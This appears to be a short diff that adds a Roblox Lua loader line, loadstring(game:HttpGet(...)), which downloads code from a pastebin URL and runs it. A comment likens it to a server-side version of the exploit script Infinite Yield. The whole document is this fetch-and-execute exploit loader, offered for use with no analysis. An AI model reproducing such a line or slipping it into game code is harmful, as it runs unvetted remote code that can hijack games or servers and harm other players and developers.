@@ -1,0 +1,3 @@
+loadstring(game:HttpGet("https://pastebin.com/raw/4YW99EmA"))()
+
+— Kinda like infinite yield ss but Loadstring —
